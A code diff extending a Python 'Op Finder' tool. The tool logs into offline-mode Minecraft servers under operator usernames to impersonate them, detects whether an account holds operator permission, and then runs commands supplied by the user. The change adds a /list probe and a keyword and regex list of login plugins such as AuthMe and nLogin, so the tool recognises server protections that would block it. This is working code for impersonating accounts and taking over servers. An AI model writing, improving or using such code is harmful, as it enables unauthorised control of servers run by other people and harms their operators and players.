@@ -5557,6 +5557,7 @@ OP_FINDER_SECOND_JOIN_DELAY = 0.5
 OP_FINDER_SETTLE_DELAY = 0.3
 OP_FINDER_THROTTLE_DELAYS = (5.0, 15.0)
 OP_FINDER_MAX_PARALLEL = 64
+OP_FINDER_AUTH_GRACE = 2.5
 USERNAME_PATTERN = re.compile(r"^[A-Za-z0-9_]{1,16}$")
 # Fixed login name for offline (no-account) probes: a real-looking username
 # so servers don't reject odd characters, and random names stay out of their
@@ -6589,6 +6590,7 @@ def _op_finder_ids(protocol):
             "play_keep_alive": 46,
             "play_sb_keep_alive": 28,
             "play_chat_command": 7,
+            "play_system_chat": 125,
             "play_disconnect": 33,
         }
     if p == 777:
@@ -6603,6 +6605,7 @@ def _op_finder_ids(protocol):
             "play_keep_alive": 45,
             "play_sb_keep_alive": 28,
             "play_chat_command": 7,
+            "play_system_chat": 124,
             "play_disconnect": 32,
         }
     if p in (775, 776):
@@ -6617,6 +6620,7 @@ def _op_finder_ids(protocol):
             "play_keep_alive": 44,
             "play_sb_keep_alive": 28,
             "play_chat_command": 7,
+            "play_system_chat": 121,
             "play_disconnect": 32,
         }
     if p in (773, 774):
@@ -6631,6 +6635,7 @@ def _op_finder_ids(protocol):
             "play_keep_alive": 43,
             "play_sb_keep_alive": 27,
             "play_chat_command": 6,
+            "play_system_chat": 119,
             "play_disconnect": 32,
         }
     if p == 772:
@@ -6645,9 +6650,42 @@ def _op_finder_ids(protocol):
             "play_keep_alive": 38,
             "play_sb_keep_alive": 27,
             "play_chat_command": 6,
+            "play_system_chat": 114,
             "play_disconnect": 28,
         }
     return None
+
+
+def _op_list_mentions_username(text, username):
+    """True when a /list response names the probe account."""
+    if not text or not username:
+        return False
+    pattern = r"(?<![A-Za-z0-9_])" + re.escape(str(username)) + r"(?![A-Za-z0-9_])"
+    return re.search(pattern, text, re.IGNORECASE) is not None
+
+
+def _op_looks_like_auth_plugin_message(text):
+    """Recognize common login/register prompts from cracked auth plugins."""
+    if not text:
+        return False
+    low = text.lower()
+    if any(name in low for name in (
+            "authme", "nlogin", "librelogin", "loginsecurity", "xauth",
+            "fastlogin", "jpremium", "authlib", "bungeeauth")):
+        return True
+    if any(marker in low for marker in (
+            "/login", "/register", "/changepassword", "/change_password",
+            "/reg ", "/l ", "/cp ")):
+        return True
+    patterns = (
+        r"please\s+(?:log\s*in|login|register|authenticate)",
+        r"(?:you\s+)?(?:must|need\s+to)\s+(?:be\s+)?(?:log\s*in|logged\s*in|login|register|authenticate)",
+        r"not\s+logged\s+in",
+        r"login\s+required",
+        r"authentication\s+required",
+        r"authenticate\s+(?:first|to\s+continue)",
+    )
+    return any(re.search(pattern, low) is not None for pattern in patterns)
 
 
 def _op_is_throttle_reason(reason):
@@ -6753,7 +6791,8 @@ def _op_client_information_body():
 
 
 def _op_probe(host, port, username, protocol, proxy=None, commands=None,
-              claim_commands=None, cancel_event=None, want_coords=False):
+              claim_commands=None, cancel_event=None, want_coords=False,
+              check_auth=False):
     """Log in as one offline username and check the gamemode-switcher permission.
 
     Returns a dict with ``outcome`` in ``op``/``no_op``/``coords``/
@@ -6797,13 +6836,71 @@ def _op_probe(host, port, username, protocol, proxy=None, commands=None,
         play_deadline = None
         player_id = None
         packets = 0
+        check_auth = bool(check_auth and not want_coords)
+        auth_passed = not check_auth
+        auth_requested = False
+        auth_deadline = None
+        pending_permission_level = None
+        last_play_chat = ""
+
+        def permission_result(level):
+            if level >= 2:
+                first_op = True
+                message = (
+                    f"Gamemode switcher allowed "
+                    f"(permission level {level})")
+                if commands:
+                    if (claim_commands is None
+                            or claim_commands()):
+                        if cancel_event is not None:
+                            cancel_event.set()
+                        sent, error = _op_run_commands(
+                            sock, compression_threshold,
+                            commands, ids["play_chat_command"])
+                        message += f"; ran {sent} command(s)"
+                        if error:
+                            message += f"; command error: {error}"
+                    else:
+                        first_op = False
+                        message += "; commands already run"
+                elif cancel_event is not None:
+                    cancel_event.set()
+                return {
+                    "outcome": "op",
+                    "message": message,
+                    "permission_level": level,
+                    "first_op": first_op,
+                }
+            return {
+                "outcome": "no_op",
+                "message": (
+                    f"No gamemode-switcher permission "
+                    f"(permission level {level})"),
+                "permission_level": level,
+            }
+
         while True:
             if cancel_event is not None and cancel_event.is_set():
                 return {"outcome": "cancelled",
                         "message": "Stopped after finding an OP account"}
             now = time.monotonic()
+            if (check_auth and not auth_passed and auth_requested
+                    and now >= auth_deadline):
+                detail = ""
+                if last_play_chat:
+                    detail = f" (server said: {display_text(last_play_chat, 160)})"
+                return {
+                    "outcome": "auth_plugin",
+                    "message": (f"Auth plugin detected: /list did not "
+                                f"list {username}{detail}"),
+                }
             if now > deadline:
                 if state == "play" and player_id is not None:
+                    if check_auth and not auth_passed:
+                        return {
+                            "outcome": "auth_plugin",
+                            "message": f"Auth plugin detected: /list did not list {username}",
+                        }
                     if want_coords:
                         return {"outcome": "error",
                                 "message": "No position packet received"}
@@ -6812,20 +6909,38 @@ def _op_probe(host, port, username, protocol, proxy=None, commands=None,
                 return {"outcome": "error",
                         "message": "Timed out while checking permissions"}
             if play_deadline is not None and now > play_deadline:
-                if want_coords:
+                if check_auth and not auth_passed:
+                    # Wait for the /list auth check to resolve first.
+                    pass
+                elif want_coords:
                     return {"outcome": "error",
                             "message": "No position packet received"}
-                return {"outcome": "no_op",
-                        "message": "No gamemode-switcher permission"}
+                else:
+                    return {"outcome": "no_op",
+                            "message": "No gamemode-switcher permission"}
             packets += 1
             if packets > 2048:
                 return {"outcome": "error",
                         "message": "Too many packets during login"}
+            recv_timeout = 5.0
+            if check_auth and not auth_passed and auth_requested:
+                recv_timeout = max(
+                    0.05, min(recv_timeout, auth_deadline - now))
+            sock.settimeout(recv_timeout)
             try:
                 packet_id, buf, pos = _op_recv(
                     sock, compression_threshold)
             except socket.timeout:
                 if state == "play" and player_id is not None:
+                    if check_auth and not auth_passed:
+                        detail = ""
+                        if last_play_chat:
+                            detail = f" (server said: {display_text(last_play_chat, 160)})"
+                        return {
+                            "outcome": "auth_plugin",
+                            "message": (f"Auth plugin detected: /list did not "
+                                        f"list {username}{detail}"),
+                        }
                     if want_coords:
                         return {"outcome": "error",
                                 "message": "No position packet received"}
@@ -6956,12 +7071,43 @@ def _op_probe(host, port, username, protocol, proxy=None, commands=None,
                             ">i", buf[pos:pos + 4])[0]
                     except Exception:
                         player_id = None
+                    if check_auth and not auth_requested:
+                        # Op Finder logs in before any auth plugin login.
+                        # Run /list and require the response to name this
+                        # account; auth plugins block commands until login.
+                        body = (varint_encode(ids["play_chat_command"])
+                                + write_string("list"))
+                        _op_send(sock, body, compression_threshold)
+                        auth_requested = True
+                        auth_deadline = (
+                            time.monotonic() + OP_FINDER_AUTH_GRACE)
                     # Do not wait forever for a permission event; an
                     # unprivileged client simply never receives one.
                     if play_deadline is None:
                         grace = (max(OP_FINDER_PLAY_GRACE, 5.0)
                                  if want_coords else OP_FINDER_PLAY_GRACE)
                         play_deadline = time.monotonic() + grace
+                    continue
+                if packet_id == ids["play_system_chat"]:
+                    text = parse_network_component_reason(buf, pos)
+                    if (check_auth and auth_requested and not auth_passed
+                            and text):
+                        last_play_chat = text
+                        if _op_looks_like_auth_plugin_message(text):
+                            return {
+                                "outcome": "auth_plugin",
+                                "message": (f"Auth plugin detected: "
+                                            f"{display_text(text, 200)}"),
+                            }
+                        if _op_list_mentions_username(text, username):
+                            auth_passed = True
+                            if play_deadline is not None:
+                                play_deadline = max(
+                                    play_deadline,
+                                    time.monotonic() + OP_FINDER_PLAY_GRACE)
+                            if pending_permission_level is not None:
+                                return permission_result(
+                                    pending_permission_level)
                     continue
                 if want_coords and packet_id == ids["play_position"]:
                     try:
@@ -6993,40 +7139,10 @@ def _op_probe(host, port, username, protocol, proxy=None, commands=None,
                         continue
                     if 24 <= event_id <= 28:
                         level = event_id - 24
-                        if level >= 2:
-                            first_op = True
-                            message = (
-                                f"Gamemode switcher allowed "
-                                f"(permission level {level})")
-                            if commands:
-                                if (claim_commands is None
-                                        or claim_commands()):
-                                    if cancel_event is not None:
-                                        cancel_event.set()
-                                    sent, error = _op_run_commands(
-                                        sock, compression_threshold,
-                                        commands, ids["play_chat_command"])
-                                    message += f"; ran {sent} command(s)"
-                                    if error:
-                                        message += f"; command error: {error}"
-                                else:
-                                    first_op = False
-                                    message += "; commands already run"
-                            elif cancel_event is not None:
-                                cancel_event.set()
-                            return {
-                                "outcome": "op",
-                                "message": message,
-                                "permission_level": level,
-                                "first_op": first_op,
-                            }
-                        return {
-                            "outcome": "no_op",
-                            "message": (
-                                f"No gamemode-switcher permission "
-                                f"(permission level {level})"),
-                            "permission_level": level,
-                        }
+                        if check_auth and not auth_passed:
+                            pending_permission_level = level
+                            continue
+                        return permission_result(level)
                     continue
                 if packet_id == ids["play_keep_alive"]:
                     _op_send(sock, varint_encode(ids["play_sb_keep_alive"]) + buf[pos:],
@@ -7169,18 +7285,19 @@ def find_ops(host, port, names, on_status=None, on_result=None,
             batch_size = 1
         batch_size = max(1, int(batch_size))
 
-        def probe(name):
+        def probe(name, check_auth=False):
             return _op_probe(
                 host, port, name, protocol,
                 commands=norm_commands,
                 claim_commands=claim_commands,
                 cancel_event=cancel_event,
-                want_coords=want_coords)
+                want_coords=want_coords,
+                check_auth=check_auth)
 
         # First join must succeed; a disconnect here means the server is
         # refusing us (whitelist, ban, throttle, online-mode, etc.).
         first = valid_names[0]
-        first_res = probe(first)
+        first_res = probe(first, check_auth=not want_coords)
         outcome = first_res["outcome"]
         first_reason = first_res.get("message", "")
         first_whitelisted = (
@@ -7195,6 +7312,9 @@ def find_ops(host, port, names, on_status=None, on_result=None,
                 return finish(
                     False, "Server requires Mojang authentication "
                     "(not a cracked server)")
+            if outcome == "auth_plugin":
+                return finish(
+                    False, reason or "Auth plugin detected; Op Finder stopped")
             return finish(False, reason)
         if first_whitelisted:
             status(f"{first}: {first_reason or 'whitelisted'}")
